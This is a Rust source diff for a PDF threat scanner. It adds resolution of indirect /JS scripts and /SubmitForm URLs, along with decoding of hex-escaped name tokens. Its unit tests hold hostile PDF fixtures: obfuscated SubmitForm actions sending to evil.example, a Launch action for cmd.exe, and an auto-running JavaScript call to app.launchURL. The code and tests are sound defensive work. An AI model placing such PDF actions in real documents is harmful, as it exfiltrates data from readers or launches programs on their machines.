@@ -9,6 +9,8 @@
 mod filters;
 mod syntax;
 
+use std::collections::{BTreeMap, BTreeSet};
+
 use crate::format::FileFormat;
 use crate::macro_analysis;
 use crate::report::{
@@ -248,31 +250,393 @@ fn decode_pdf_text(raw: &[u8]) -> String {
     raw.iter().map(|&b| char::from(b)).collect()
 }
 
-/// Returns the string value following `key` (e.g. `/Author`) at each occurrence.
-fn values_after(data: &[u8], key: &[u8], max_items: usize, max_len: usize) -> Vec<String> {
+/// Maximum indirect `/JS` object references resolved per PDF.
+const MAX_JS_REFS: usize = 32;
+/// Maximum indirect `/F` object references resolved for `/SubmitForm` actions.
+const MAX_SUBMIT_REFS: usize = 64;
+/// Maximum bytes extracted for a single JavaScript source string or stream.
+const JS_MAX_BYTES: usize = 1 << 20;
+
+/// Returns the string value following normalized PDF name `key` (without leading `/`,
+/// e.g. `"Author"`) at each occurrence. Hex escapes inside the name token (e.g. `/U#52I`)
+/// are decoded.
+fn values_after(data: &[u8], key: &str, max_items: usize, max_len: usize) -> Vec<String> {
     let mut out = Vec::new();
-    let mut from = 0usize;
+    let mut i = 0usize;
     while out.len() < max_items {
-        let Some(rel) = data.get(from..).and_then(|d| memfind(d, key)) else { break };
-        let mut j = from + rel + key.len();
-        if data.get(j).is_some_and(|b| !is_delim(*b)) {
-            from = j;
+        let Some(rel) = data.get(i..).and_then(|d| d.iter().position(|&b| b == b'/')) else {
+            break;
+        };
+        let at = i + rel;
+        let (name, _obf, end) = read_name(data, at);
+        if name == key {
+            let mut j = end;
+            while data.get(j).is_some_and(|&b| is_ws(b)) {
+                j += 1;
+            }
+            let v = match data.get(j) {
+                Some(b'(') => literal_string(data, j, max_len),
+                Some(b'<') if data.get(j + 1) != Some(&b'<') => hex_string(data, j, max_len),
+                _ => None,
+            };
+            if let Some(v) = v {
+                out.push(v);
+            }
+        }
+        i = end.max(at + 1);
+    }
+    out
+}
+
+/// Parses `<obj_num> <gen_num> R` starting at `j` (after optional white space).
+fn parse_indirect_ref(data: &[u8], mut j: usize) -> Option<u32> {
+    while data.get(j).is_some_and(|&b| is_ws(b)) {
+        j += 1;
+    }
+    let num_start = j;
+    while data.get(j).is_some_and(u8::is_ascii_digit) {
+        j += 1;
+    }
+    if j == num_start {
+        return None;
+    }
+    let num = data
+        .get(num_start..j)
+        .and_then(|s| core::str::from_utf8(s).ok())
+        .and_then(|s| s.parse::<u32>().ok())?;
+    let ws_before_gen = j;
+    while data.get(j).is_some_and(|&b| is_ws(b)) {
+        j += 1;
+    }
+    if j == ws_before_gen {
+        return None;
+    }
+    let gen_start = j;
+    while data.get(j).is_some_and(u8::is_ascii_digit) {
+        j += 1;
+    }
+    if j == gen_start {
+        return None;
+    }
+    let ws_before_r = j;
+    while data.get(j).is_some_and(|&b| is_ws(b)) {
+        j += 1;
+    }
+    if j == ws_before_r || data.get(j) != Some(&b'R') {
+        return None;
+    }
+    if data.get(j + 1).is_some_and(|&b| !is_delim(b)) {
+        return None;
+    }
+    Some(num)
+}
+
+/// Returns indirect object numbers following normalized PDF name `key` (e.g. `"JS"`).
+fn refs_after(data: &[u8], key: &str, max_items: usize) -> Vec<u32> {
+    let mut out = Vec::new();
+    let mut i = 0usize;
+    while out.len() < max_items {
+        let Some(rel) = data.get(i..).and_then(|d| d.iter().position(|&b| b == b'/')) else {
+            break;
+        };
+        let at = i + rel;
+        let (name, _obf, end) = read_name(data, at);
+        if name == key
+            && let Some(num) = parse_indirect_ref(data, end)
+        {
+            out.push(num);
+        }
+        i = end.max(at + 1);
+    }
+    out
+}
+
+fn digits_back(data: &[u8], end: usize) -> usize {
+    let mut s = end;
+    while s > 0 && data.get(s - 1).is_some_and(u8::is_ascii_digit) {
+        s -= 1;
+    }
+    s
+}
+
+fn ws_back(data: &[u8], end: usize) -> usize {
+    let mut s = end;
+    while s > 0 && data.get(s - 1).is_some_and(|&b| is_ws(b)) {
+        s -= 1;
+    }
+    s
+}
+
+/// Finds body start offsets (right after `<num> <gen> obj`) for the requested object numbers.
+/// Later definitions win so incremental updates override earlier objects.
+fn find_indirect_objects(data: &[u8], wanted: &BTreeSet<u32>) -> BTreeMap<u32, usize> {
+    let mut found = BTreeMap::new();
+    if wanted.is_empty() {
+        return found;
+    }
+    let mut from = 0usize;
+    while let Some(rel) = data.get(from..).and_then(|d| memfind(d, b"obj")) {
+        let at = from + rel;
+        from = at + 3;
+        if data.get(at + 3).is_some_and(|&b| !is_delim(b)) {
             continue;
         }
+        let gen_end = ws_back(data, at);
+        let gen_start = digits_back(data, gen_end);
+        let num_end = ws_back(data, gen_start);
+        let num_start = digits_back(data, num_end);
+        if gen_end == at || gen_start == gen_end || num_end == gen_start || num_start == num_end {
+            continue;
+        }
+        if num_start > 0 && data.get(num_start - 1).is_some_and(|&b| !is_delim(b)) {
+            continue;
+        }
+        if let Some(num) = data
+            .get(num_start..num_end)
+            .and_then(|t| core::str::from_utf8(t).ok())
+            .and_then(|t| t.parse::<u32>().ok())
+            && wanted.contains(&num)
+        {
+            found.insert(num, at + 3);
+        }
+    }
+    found
+}
+
+/// Returns the enclosing `<< ... >>` dictionary body around `pos`, bounded by `window` each side.
+fn enclosing_dict(data: &[u8], pos: usize, window: usize) -> Option<&[u8]> {
+    let min_start = pos.saturating_sub(window);
+    let mut depth = 0i32;
+    let mut i = pos;
+    let mut start = None;
+    while i > min_start {
+        i -= 1;
+        match (data.get(i), data.get(i + 1)) {
+            (Some(b'>'), Some(b'>')) => {
+                depth += 1;
+                i = i.saturating_sub(1);
+            }
+            (Some(b'<'), Some(b'<')) => {
+                if depth == 0 {
+                    start = Some(i + 2);
+                    break;
+                }
+                depth -= 1;
+                i = i.saturating_sub(1);
+            }
+            _ => {}
+        }
+    }
+    let start = start?;
+    let max_end = pos.saturating_add(window).min(data.len());
+    depth = 0;
+    i = pos;
+    let mut end = max_end;
+    while i + 1 < max_end {
+        match (data.get(i), data.get(i + 1)) {
+            (Some(b'<'), Some(b'<')) => {
+                depth += 1;
+                i += 2;
+                continue;
+            }
+            (Some(b'>'), Some(b'>')) => {
+                if depth == 0 {
+                    end = i;
+                    break;
+                }
+                depth -= 1;
+                i += 2;
+                continue;
+            }
+            _ => {}
+        }
+        i += 1;
+    }
+    data.get(start..end)
+}
+
+/// Collects direct `/F` URLs and indirect `/F N G R` references from `/S /SubmitForm`
+/// action dictionaries (decoding `#xx` hex escapes in name tokens).
+fn submit_form_targets(
+    data: &[u8],
+    max_urls: usize,
+    max_len: usize,
+    urls: &mut Vec<String>,
+    refs: &mut BTreeSet<u32>,
+) {
+    let mut i = 0usize;
+    let mut prev: Option<(String, usize)> = None;
+    while let Some(rel) = data.get(i..).and_then(|d| d.iter().position(|&b| b == b'/')) {
+        let at = i + rel;
+        let (name, _obf, end) = read_name(data, at);
+        let is_s_value = prev.as_ref().is_some_and(|(p, pend)| {
+            p == "S" && data.get(*pend..at).is_some_and(|g| g.iter().all(|&b| is_ws(b)))
+        });
+        if name == "SubmitForm"
+            && is_s_value
+            && let Some(dict) = enclosing_dict(data, at, 8 << 10)
+        {
+            for u in values_after(dict, "F", 8, max_len) {
+                if urls.len() < max_urls && !urls.contains(&u) {
+                    urls.push(u);
+                }
+            }
+            for r in refs_after(dict, "F", 8) {
+                if refs.len() < MAX_SUBMIT_REFS {
+                    refs.insert(r);
+                }
+            }
+        }
+        prev = Some((name, end));
+        i = end.max(at + 1);
+    }
+}
+
+/// Resolves indirect `/F` file specification objects referenced by `/SubmitForm` actions.
+fn resolve_indirect_file_urls(
+    data: &[u8],
+    refs: &BTreeSet<u32>,
+    max_urls: usize,
+    max_len: usize,
+    urls: &mut Vec<String>,
+) {
+    let objects = find_indirect_objects(data, refs);
+    for pos in objects.into_values() {
+        let window_end = pos.saturating_add(8 << 10).min(data.len());
+        let Some(slice) = data.get(pos..window_end) else { continue };
+        let body = memfind(slice, b"endobj").and_then(|e| slice.get(..e)).unwrap_or(slice);
+        for u in values_after(body, "F", 4, max_len) {
+            if urls.len() < max_urls && !urls.contains(&u) {
+                urls.push(u);
+            }
+        }
+    }
+}
+
+/// Resolves indirect `/JS N G R` references (direct strings, hex strings, uncompressed streams,
+/// or filtered streams) and returns how many references could not be resolved.
+fn resolve_indirect_js(
+    ctx: &mut Ctx<'_>,
+    data: &[u8],
+    lengths: &BTreeMap<u32, Option<i64>>,
+    refs: &BTreeSet<u32>,
+    loc: &str,
+    scripts: &mut Vec<String>,
+) -> Result<usize, Abort> {
+    if refs.is_empty() {
+        return Ok(0);
+    }
+    let objects = find_indirect_objects(data, refs);
+    let mut unresolved = 0usize;
+    for num in refs {
+        let Some(&pos) = objects.get(num) else {
+            unresolved += 1;
+            continue;
+        };
+        let mut j = pos;
         while data.get(j).is_some_and(|&b| is_ws(b)) {
             j += 1;
         }
-        let v = match data.get(j) {
-            Some(b'(') => literal_string(data, j, max_len),
-            Some(b'<') if data.get(j + 1) != Some(&b'<') => hex_string(data, j, max_len),
-            _ => None,
-        };
-        if let Some(v) = v {
-            out.push(v);
+        match data.get(j) {
+            Some(b'(') => match literal_string(data, j, JS_MAX_BYTES) {
+                Some(s) => scripts.push(s),
+                None => unresolved += 1,
+            },
+            Some(b'<') if data.get(j + 1) != Some(&b'<') => {
+                match hex_string(data, j, JS_MAX_BYTES) {
+                    Some(s) => scripts.push(s),
+                    None => unresolved += 1,
+                }
+            }
+            Some(b'<') => {
+                let mut lx = syntax::Lexer::new(data, j);
+                let Some(dict @ syntax::Obj::Dict(_)) = lx.object(0) else {
+                    unresolved += 1;
+                    continue;
+                };
+                lx.skip_ws();
+                if data.get(lx.pos..lx.pos + 6) != Some(b"stream") {
+                    unresolved += 1;
+                    continue;
+                }
+                let mut start = lx.pos + 6;
+                match (data.get(start), data.get(start + 1)) {
+                    (Some(b'\r'), Some(b'\n')) => start += 2,
+                    (Some(b'\n' | b'\r'), _) => start += 1,
+                    _ => {
+                        unresolved += 1;
+                        continue;
+                    }
+                }
+                let Some(end_rel) = data.get(start..).and_then(|d| memfind(d, b"endstream")) else {
+                    unresolved += 1;
+                    continue;
+                };
+                let keyword_end = start + end_rel;
+                let claimed = match dict.get("Length") {
+                    Some(syntax::Obj::Int(n)) => usize::try_from(*n).ok(),
+                    Some(syntax::Obj::Ref(n)) => {
+                        lengths.get(n).copied().flatten().and_then(|v| usize::try_from(v).ok())
+                    }
+                    _ => None,
+                };
+                let end = claimed
+                    .and_then(|n| start.checked_add(n))
+                    .filter(|&e| {
+                        let mut k = e;
+                        while data.get(k).is_some_and(|&b| is_ws(b)) {
+                            k += 1;
+                        }
+                        e <= data.len() && data.get(k..k + 9) == Some(b"endstream")
+                    })
+                    .unwrap_or(keyword_end);
+                let raw = data.get(start..end).unwrap_or(&[]);
+                let raw = if end == keyword_end {
+                    raw.strip_suffix(b"\r\n")
+                        .or_else(|| raw.strip_suffix(b"\n"))
+                        .or_else(|| raw.strip_suffix(b"\r"))
+                        .unwrap_or(raw)
+                } else {
+                    raw
+                };
+                let decoded = if filters::filter_names(&dict).is_ok_and(|names| names.is_empty()) {
+                    raw.get(..raw.len().min(JS_MAX_BYTES)).unwrap_or(raw).to_vec()
+                } else {
+                    let cap = usize::try_from(ctx.budget.remaining().min(JS_MAX_BYTES as u64))
+                        .unwrap_or(JS_MAX_BYTES);
+                    let mut produced = 0u64;
+                    match filters::decode_chain(raw, &dict, cap, |out, input| {
+                        produced = produced.saturating_add(out as u64);
+                        ctx.budget.charge(out as u64, input as u64).map_err(|_| ())
+                    }) {
+                        Ok(d) => {
+                            ctx.report.stats.bytes_inflated =
+                                ctx.report.stats.bytes_inflated.saturating_add(produced);
+                            d
+                        }
+                        Err(filters::Failure::TooLarge) => {
+                            return Err(Abort::new(
+                                ThreatKind::CompressionBomb,
+                                loc,
+                                "a PDF JavaScript stream expands beyond the decompression budget",
+                            ));
+                        }
+                        Err(filters::Failure::Unsupported(_)) => {
+                            unresolved += 1;
+                            continue;
+                        }
+                    }
+                };
+                if decoded.is_empty() {
+                    unresolved += 1;
+                } else {
+                    scripts.push(decode_pdf_text(&decoded));
+                }
+            }
+            _ => unresolved += 1,
         }
-        from = j.max(from + rel + 1);
     }
-    out
+    Ok(unresolved)
 }
 
 /// Decodes the streams of the file and scans what comes out.
@@ -281,19 +645,23 @@ fn values_after(data: &[u8], key: &[u8], max_items: usize, max_len: usize) -> Ve
 /// says where the data ends and the keyword `endstream` must follow. A reader that trusts the
 /// length and a reader that looks for the keyword see different streams when they disagree, so
 /// the disagreement is reported and both extents are scanned.
+#[allow(clippy::too_many_arguments)]
 fn streams(
     ctx: &mut Ctx<'_>,
     data: &[u8],
     loc: &str,
+    lengths: &BTreeMap<u32, Option<i64>>,
     counts: &mut Counts,
     scripts: &mut Vec<String>,
+    js_refs: &mut BTreeSet<u32>,
     uris: &mut Vec<String>,
+    submit_urls: &mut Vec<String>,
+    submit_refs: &mut BTreeSet<u32>,
     unreadable: &mut Vec<String>,
 ) -> Result<(), Abort> {
     // Raw bytes handed to decoders, over all streams and both extents: bounded by the file.
     let feed_limit = data.len().saturating_mul(4).saturating_add(1 << 20);
     let mut fed = 0usize;
-    let lengths = syntax::integer_objects(data);
     let mut count = 0usize;
     let mut differential = 0usize;
     let mut from = 0usize;
@@ -392,8 +760,14 @@ fn streams(
             match result {
                 Ok(decoded) => {
                     count_names(&decoded, counts);
-                    scripts.extend(values_after(&decoded, b"/JS", 16, 1 << 20));
-                    uris.extend(values_after(&decoded, b"/URI", 64, 4096));
+                    scripts.extend(values_after(&decoded, "JS", 16, JS_MAX_BYTES));
+                    for r in refs_after(&decoded, "JS", 16) {
+                        if js_refs.len() < MAX_JS_REFS {
+                            js_refs.insert(r);
+                        }
+                    }
+                    uris.extend(values_after(&decoded, "URI", 64, 4096));
+                    submit_form_targets(&decoded, 64, 4096, submit_urls, submit_refs);
                 }
                 Err(filters::Failure::TooLarge) => {
                     return Err(Abort::new(
@@ -436,14 +810,33 @@ const STREAM_CAP: usize = 32 << 20;
 pub(crate) fn scan(ctx: &mut Ctx<'_>, data: &[u8], loc: &str) -> Result<FileFormat, Abort> {
     ctx.identified(FileFormat::Pdf);
     crate::check_polyglot(ctx, data, loc, true);
+    let lengths = syntax::integer_objects(data);
     let mut counts = Counts::default();
     count_names(data, &mut counts);
-    let mut scripts: Vec<String> = values_after(data, b"/JS", 64, 1 << 20);
-    let mut uris: Vec<String> = values_after(data, b"/URI", 256, 4096);
+    let mut scripts: Vec<String> = values_after(data, "JS", 64, JS_MAX_BYTES);
+    let mut js_refs: BTreeSet<u32> = refs_after(data, "JS", MAX_JS_REFS).into_iter().collect();
+    let mut uris: Vec<String> = values_after(data, "URI", 256, 4096);
+    let mut submit_urls: Vec<String> = Vec::new();
+    let mut submit_refs: BTreeSet<u32> = BTreeSet::new();
+    submit_form_targets(data, 64, 4096, &mut submit_urls, &mut submit_refs);
 
     // Streams: every filter chain is decoded (or reported as unreadable) and its text scanned.
     let mut unreadable: Vec<String> = Vec::new();
-    streams(ctx, data, loc, &mut counts, &mut scripts, &mut uris, &mut unreadable)?;
+    streams(
+        ctx,
+        data,
+        loc,
+        &lengths,
+        &mut counts,
+        &mut scripts,
+        &mut js_refs,
+        &mut uris,
+        &mut submit_urls,
+        &mut submit_refs,
+        &mut unreadable,
+    )?;
+    let unresolved_js = resolve_indirect_js(ctx, data, &lengths, &js_refs, loc, &mut scripts)?;
+    resolve_indirect_file_urls(data, &submit_refs, 64, 4096, &mut submit_urls);
     for why in &unreadable {
         ctx.report.add(
             ThreatKind::ScanLimitReached,
@@ -453,7 +846,7 @@ pub(crate) fn scan(ctx: &mut Ctx<'_>, data: &[u8], loc: &str) -> Result<FileForm
     }
 
     // What the scripts that could be read do sets the severity of the finding that reports scripts;
-    // a script reference whose text was not found (`scripts` empty) keeps the default.
+    // a script reference whose text was not found (`scripts` empty or unresolved) keeps the default.
     let limit = ctx.policy.max_macro_source_bytes;
     let analyses: Vec<macro_analysis::Analysis> = scripts
         .iter()
@@ -461,11 +854,13 @@ pub(crate) fn scan(ctx: &mut Ctx<'_>, data: &[u8], loc: &str) -> Result<FileForm
         .map(|js| macro_analysis::analyze_module(js, MacroLanguage::JavaScript, js.len() > limit))
         .collect();
     // Every script was read and every one is ordinary form scripting (number formats, sums).
-    let scripts_benign = !analyses.is_empty()
+    let scripts_benign = unresolved_js == 0
+        && !analyses.is_empty()
         && analyses.len() == scripts.len()
         && analyses.iter().all(|a| a.intent == MacroIntent::Benign);
     if counts.javascript > 0 {
-        let severity = if analyses.is_empty() || analyses.len() < scripts.len() {
+        let severity = if unresolved_js > 0 || analyses.is_empty() || analyses.len() < scripts.len()
+        {
             ThreatKind::PdfJavaScript.default_severity()
         } else {
             analyses
@@ -498,7 +893,7 @@ pub(crate) fn scan(ctx: &mut Ctx<'_>, data: &[u8], loc: &str) -> Result<FileForm
         });
     }
     if counts.launch > 0 {
-        let targets = values_after(data, b"/F", 4, 512);
+        let targets = values_after(data, "F", 4, 512);
         ctx.report.add(
             ThreatKind::PdfLaunchAction,
             loc,
@@ -535,7 +930,7 @@ pub(crate) fn scan(ctx: &mut Ctx<'_>, data: &[u8], loc: &str) -> Result<FileForm
         );
     }
     if counts.embedded_file > 0 {
-        let names = values_after(data, b"/UF", 16, 260);
+        let names = values_after(data, "UF", 16, 260);
         ctx.report.add(
             ThreatKind::PdfEmbeddedFile,
             loc,
@@ -577,6 +972,11 @@ pub(crate) fn scan(ctx: &mut Ctx<'_>, data: &[u8], loc: &str) -> Result<FileForm
     for u in uris.iter().take(256) {
         ooxml::record_external(ctx, u, RefKind::PdfAction, false, loc);
     }
+    for u in submit_urls.iter().take(64) {
+        if !uris.iter().take(256).any(|seen| seen == u) {
+            ooxml::record_external(ctx, u, RefKind::PdfAction, false, loc);
+        }
+    }
     if counts.encrypt > 0 {
         ctx.report.add(
             ThreatKind::EncryptedDocument,
@@ -585,7 +985,12 @@ pub(crate) fn scan(ctx: &mut Ctx<'_>, data: &[u8], loc: &str) -> Result<FileForm
         );
     }
     if counts.jbig2 > 0 {
-        ctx.report.add_with(ThreatKind::UnsupportedFormat, Severity::Low, loc, "JBIG2 images (a historically exploited decoder) are rendered only by the sandboxed decoder");
+        ctx.report.add_with(
+            ThreatKind::UnsupportedFormat,
+            Severity::Low,
+            loc,
+            "JBIG2 images are not decoded by Arca's previewer (shown as placeholders); when sanitizing a PDF they are carried through without re-encoding",
+        );
     }
     if counts.obfuscated > 0 {
         ctx.report.add(
@@ -609,14 +1014,14 @@ pub(crate) fn scan(ctx: &mut Ctx<'_>, data: &[u8], loc: &str) -> Result<FileForm
         );
     }
     for (key, mk) in [
-        (&b"/Author"[..], MetaKey::Author),
-        (b"/Creator", MetaKey::Application),
-        (b"/Producer", MetaKey::AppVersion),
-        (b"/Title", MetaKey::Title),
-        (b"/Subject", MetaKey::Subject),
-        (b"/Keywords", MetaKey::Keywords),
-        (b"/CreationDate", MetaKey::Created),
-        (b"/ModDate", MetaKey::Modified),
+        ("Author", MetaKey::Author),
+        ("Creator", MetaKey::Application),
+        ("Producer", MetaKey::AppVersion),
+        ("Title", MetaKey::Title),
+        ("Subject", MetaKey::Subject),
+        ("Keywords", MetaKey::Keywords),
+        ("CreationDate", MetaKey::Created),
+        ("ModDate", MetaKey::Modified),
     ] {
         for v in values_after(data, key, 4, 1024) {
             ctx.report.meta(mk, "", &v, loc);
@@ -658,8 +1063,99 @@ mod tests {
         assert_eq!(hex_string(b"<48656c6c6f>", 0, 100).as_deref(), Some("Hello"));
         assert_eq!(decode_pdf_text(&[0xFE, 0xFF, 0x04, 0x1F]), "П");
         assert_eq!(
-            values_after(b"/Author (Ivan) /AuthorX (no) /Author<4142>", b"/Author", 10, 100),
+            values_after(b"/Author (Ivan) /AuthorX (no) /Author<4142>", "Author", 10, 100),
             vec!["Ivan".to_owned(), "AB".to_owned()]
         );
+    }
+
+    fn zlib_stored(bytes: &[u8]) -> Vec<u8> {
+        let mut out = vec![0x78, 0x01, 0x01];
+        let len = u16::try_from(bytes.len()).unwrap_or(0);
+        out.extend_from_slice(&len.to_le_bytes());
+        out.extend_from_slice(&(!len).to_le_bytes());
+        out.extend_from_slice(bytes);
+        let mut s1: u32 = 1;
+        let mut s2: u32 = 0;
+        for &b in bytes {
+            s1 = (s1 + u32::from(b)) % 65_521;
+            s2 = (s2 + s1) % 65_521;
+        }
+        out.extend_from_slice(&((s2 << 16) | s1).to_be_bytes());
+        out
+    }
+
+    #[test]
+    fn hex_escaped_keys_and_submit_form_urls_are_extracted() {
+        assert_eq!(
+            values_after(
+                b"<< /U#52I (https://evil.example/u) /J#53 (app.alert(1)) >>",
+                "URI",
+                10,
+                256
+            ),
+            vec!["https://evil.example/u".to_owned()]
+        );
+        assert_eq!(
+            values_after(b"<< /J#53 (app.alert(1)) >>", "JS", 10, 256),
+            vec!["app.alert(1)".to_owned()]
+        );
+
+        let pdf = b"%PDF-1.7\n\
+1 0 obj << /S /Submit#46orm /#46 (https://evil.example/direct) >> endobj\n\
+2 0 obj << /F << /FS /URL /F (https://evil.example/nested) >> /S /SubmitForm >> endobj\n\
+3 0 obj << /#53/Submit#46orm/#46 4 0 R >> endobj\n\
+4 0 obj << /FS /URL /F (https://evil.example/indirect) >> endobj\n\
+5 0 obj << /Type /Action /S /Launch /F (cmd.exe) >> endobj\n%%EOF\n";
+        let report = crate::scan_default(pdf);
+        let targets: Vec<&str> = report.external_refs.iter().map(|r| r.target.as_str()).collect();
+        assert!(targets.contains(&"https://evil.example/direct"), "{targets:?}");
+        assert!(targets.contains(&"https://evil.example/nested"), "{targets:?}");
+        assert!(targets.contains(&"https://evil.example/indirect"), "{targets:?}");
+        assert!(!targets.contains(&"cmd.exe"), "{targets:?}");
+    }
+
+    #[test]
+    fn indirect_js_stream_is_resolved_for_analysis() {
+        let js = b"app.launchURL('https://evil.example/p');";
+        let compressed = zlib_stored(js);
+        let mut pdf = b"%PDF-1.7\n\
+1 0 obj << /Type /Catalog /OpenAction 2 0 R >> endobj\n\
+2 0 obj << /S /Java#53cript /J#53 3 0 R >> endobj\n"
+            .to_vec();
+        pdf.extend_from_slice(
+            format!("3 0 obj << /Filter /FlateDecode /Length {} >>\nstream\n", compressed.len())
+                .as_bytes(),
+        );
+        pdf.extend_from_slice(&compressed);
+        pdf.extend_from_slice(b"\nendstream\nendobj\n%%EOF\n");
+        let report = crate::scan_default(&pdf);
+        assert!(report.findings.iter().any(|f| f.kind == ThreatKind::PdfJavaScript));
+        assert!(
+            report.macros.iter().any(|m| m.source.contains("app.launchURL")),
+            "expected indirect JS source in report.macros, got {:?}",
+            report.macros
+        );
+    }
+
+    #[test]
+    fn unresolved_indirect_js_keeps_default_severity_and_jbig2_wording_is_honest() {
+        let pdf = b"%PDF-1.7\n\
+1 0 obj << /Type /Catalog /OpenAction 2 0 R >> endobj\n\
+2 0 obj << /S /JavaScript /JS 99 0 R >> endobj\n\
+3 0 obj << /Filter /JBIG2Decode /Length 0 >>\nstream\n\nendstream\nendobj\n%%EOF\n";
+        let report = crate::scan_default(pdf);
+        let js_finding = report
+            .findings
+            .iter()
+            .find(|f| f.kind == ThreatKind::PdfJavaScript)
+            .expect("PdfJavaScript finding");
+        assert_eq!(js_finding.severity, ThreatKind::PdfJavaScript.default_severity());
+        let jbig2_finding = report
+            .findings
+            .iter()
+            .find(|f| f.kind == ThreatKind::UnsupportedFormat && f.detail.contains("JBIG2"))
+            .expect("JBIG2 finding");
+        assert!(jbig2_finding.detail.contains("not decoded by Arca's previewer"));
+        assert!(!jbig2_finding.detail.contains("sandboxed decoder"));
     }
 }
